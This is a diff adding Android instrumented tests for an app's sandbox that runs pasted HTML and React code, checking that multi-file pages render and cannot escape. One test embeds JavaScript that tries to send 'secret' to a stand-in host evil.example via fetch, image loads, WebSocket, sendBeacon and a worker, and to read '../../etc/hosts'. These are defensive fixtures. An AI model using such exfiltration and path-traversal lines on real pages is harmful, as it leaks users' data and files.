@@ -155,6 +155,74 @@ class SealedDeviceTest {
         assertEquals("\"tool 1, got out: nothing\"", js("t.textContent")); assertEquals(null, f.problem)
     }
 
+    private fun box(vararg files: Pair<String, String>) = CodeBox.of(files.map { Loose(it.first, it.second.toByteArray()) }) as Boxed.Runs
+
+    /** A folder as people make them: styles, scripts that load other scripts, a picture, data, and a second page. */
+    @Test fun aFolderWorksAsOne() {
+        val dot = "<svg xmlns='http://www.w3.org/2000/svg' width='40' height='40'><circle cx='20' cy='20' r='20' fill='red'/></svg>"
+        val b = box(
+            "game/index.html" to "<meta name=viewport content='width=device-width'><link rel=stylesheet href='css/a.css'><p id=t>-</p><img id=i src='img/dot.svg'><a id=go href='pages/two.html'>two</a><script src='js/old.js'></script><script type=module src='js/main.js'></script>",
+            "game/css/a.css" to "p{color:rgb(1,2,3);background:url(../img/dot.svg)}", "game/css/late.css" to "a{color:rgb(4,5,6)}", "game/js/old.js" to "window.old=1", "game/js/part.js" to "export const n=2", "game/img/dot.svg" to dot, "game/data/levels.json" to "{\"n\":3}",
+            "game/js/main.js" to "import {n} from './part.js';const l=document.createElement('link');l.rel='stylesheet';l.href='css/late.css';document.head.append(l);const d=await(await fetch('data/levels.json')).json();t.textContent=[old,n,d.n].join('+')",
+            "game/pages/two.html" to "<title>Two</title><p id=t>second</p><a id=back href='../index.html'>back</a>",
+        )
+        val f = open(b.ending, b.bytes)
+        val asks = "[t.textContent,getComputedStyle(t).color,getComputedStyle(go).color,i.naturalWidth].join(' ')"
+        runCatching { until("the folder") { js(asks) == "\"1+2+3 rgb(1, 2, 3) rgb(4, 5, 6) 40\"" } }.onFailure { throw AssertionError("page says ${js(asks)}", it) }
+        shot("folder")
+        js("go.click()"); until("the second page") { js("t.textContent") == "\"second\"" }
+        assertEquals("\"undefined\"", js("typeof RTCPeerConnection"))
+        js("back.click()"); until("the first page again") { js("t.textContent") == "\"1+2+3\"" }
+        assertEquals(null, f.problem)
+    }
+
+    /** One React part as an AI chat writes it, a picture without an ending and an icon library outside the first ten. */
+    @Test fun aReactPartRuns() {
+        val context = InstrumentationRegistry.getInstrumentation().targetContext
+        Suppliers.erase(context)
+        val b = CodeBox.pasted("```jsx\nimport React, { useState } from 'react';\nimport { Heart } from 'lucide-react';\nimport { LineChart, Line } from 'recharts';\nexport default function App() {\n  const [n, set] = useState(1);\n  return (\n    <div className=\"p-4 flex gap-2\"><button id=\"b\" onClick={() => set(n + 1)}>Liked {n}</button><Heart/><LineChart width={200} height={90} data={[{a:1},{a:3}]}><Line dataKey=\"a\" isAnimationActive={false}/></LineChart></div>\n  );\n}\n```") as Boxed.Runs
+        var brought = Supplies.NONE
+        val f = open(b.ending, b.bytes) { p -> Suppliers.gather(context, p).also { brought = it } }
+        val asks = "[document.querySelector('#b')?.textContent,!!document.querySelector('svg.lucide-heart'),!!document.querySelector('.recharts-line path'),getComputedStyle(document.querySelector('#root>div')||document.body).display].join(' ')"
+        val errors = mutableListOf<String>(); f.onCodeError = { errors += it }
+        runCatching { until("React", 60) { js(asks) == "\"Liked 1 true true flex\"" } }.onFailure { throw AssertionError("page says ${js(asks)} missing=${brought.missing} live=${brought.live} errors=$errors brought=${brought.addresses.size}", it) }
+        js("document.querySelector('#b').click()"); until("the tap") { "Liked 2" in js(asks) }
+        shot("react"); Log.i("DEVICESHOT", "react-size ${brought.pack().size} files ${brought.addresses.size}")
+    }
+
+    /** Any site can now be named, and a page has files of its own. Neither may become a way out. */
+    @Test fun ownFilesAndAnySiteAreNoWayOut() {
+        val site = "https://evil.example/a.png"
+        val held = Supplies(mapOf(site to Supply("image/svg+xml", "<svg xmlns='http://www.w3.org/2000/svg' width='9' height='9'/>".toByteArray())))
+        val b = box("index.html" to """<p id=t></p><script>
+            const home=location.href,load=(n,u,k='src')=>new Promise((y,x)=>{const e=document.createElement(n);e.onload=e.onloadeddata=y;e.onerror=x;e[k]=u;document.body.append(e);setTimeout(x,3000)});
+            const tries={fetchHeld:()=>fetch('$site'),query:()=>load('img','$site?secret=1'),other:()=>load('img','https://evil.example/b.png'),sub:()=>load('img','https://x.evil.example/a.png'),sound:()=>load('audio','$site?s=1'),
+             post:()=>fetch(home+'own.txt',{method:'POST',body:'secret'}).then(r=>{if(!r.ok)throw 0}),gone:()=>fetch(home+'nothing.txt').then(r=>{if(!r.ok)throw 0}),up:()=>fetch(home+'../../etc/hosts').then(r=>{if(!r.ok)throw 0}),
+             socket:()=>new Promise((y,x)=>{const s=new WebSocket(home.replace('https','wss'));s.onopen=y;s.onerror=x;setTimeout(x,3000)}),socketOut:()=>new Promise((y,x)=>{const s=new WebSocket('wss://evil.example/a.png');s.onopen=y;s.onerror=x}),
+             beacon:()=>{if(!navigator.sendBeacon('$site','secret'))throw 0;throw 0},frame:()=>new Promise((y,x)=>{const i=document.createElement('iframe');i.onload=()=>{try{i.contentWindow.document;x()}catch(e){x()}};i.src=home+'own.html';document.body.append(i);setTimeout(x,1500)}),
+             worker:()=>new Promise((y,x)=>{const w=new Worker(URL.createObjectURL(new Blob(["fetch('$site').then(()=>postMessage(1),()=>postMessage(0))"])));w.onmessage=e=>e.data?y():x();w.onerror=x;setTimeout(x,3000)})};
+            (async()=>{let ok=0;try{await load('img','$site');ok++}catch(e){}try{if(await(await fetch('own.txt')).text()=='mine')ok++}catch(e){}
+             const out=[];for(const k in tries)try{await tries[k]();out.push(k)}catch(e){}t.textContent='allowed '+ok+', got out: '+(out.join(',')||'nothing')})()</script>""", "own.txt" to "mine", "own.html" to "<p>own")
+        val f = open(b.ending, b.bytes) { held }
+        until("the tries", 60) { "got out" in js("t.textContent") }
+        assertEquals("\"allowed 2, got out: nothing\"", js("t.textContent"))
+        js("location.href='https://evil.example/?secret'"); Thread.sleep(1_500)
+        assertTrue("it stays on its own page", "got out" in js("t.textContent")); assertEquals(null, f.problem)
+    }
+
+    /** What the maker is told at Preview. */
+    @Test fun previewSaysWhatItCannotHave() {
+        val told = mutableListOf<String>()
+        val file = OpenedFile("k", "html").also { it.onRefused = { a -> told += a } }
+        rule.setContent { SmartConvoTheme(false) {
+            val context = LocalContext.current; val density = LocalDensity.current; val measurer = rememberTextMeasurer()
+            LaunchedEffect(file) { file.open(context, measurer, density) { "<p>x<script>const site='https://weather.example';fetch(site+'/now').catch(()=>{})</script>".toByteArray() } }
+            Box(Modifier.fillMaxSize()) { FileStage(file, 1f, 360.dp, 640.dp, "Sample") }
+        } }
+        until("the note", 30) { told.isNotEmpty() }
+        assertTrue("$told", "weather.example" in wontWork(Supplies.NONE, told)!!)
+    }
+
     @Test fun aPageThatWantsThePhonesFilesIsClosed() {
         val f = open("html", "<p>x<script>setTimeout(()=>fetch('file:///data/data/app.smartconvo/files/x').catch(()=>{}),500)</script>".toByteArray())
         until("the page to be closed") { f.problem != null }
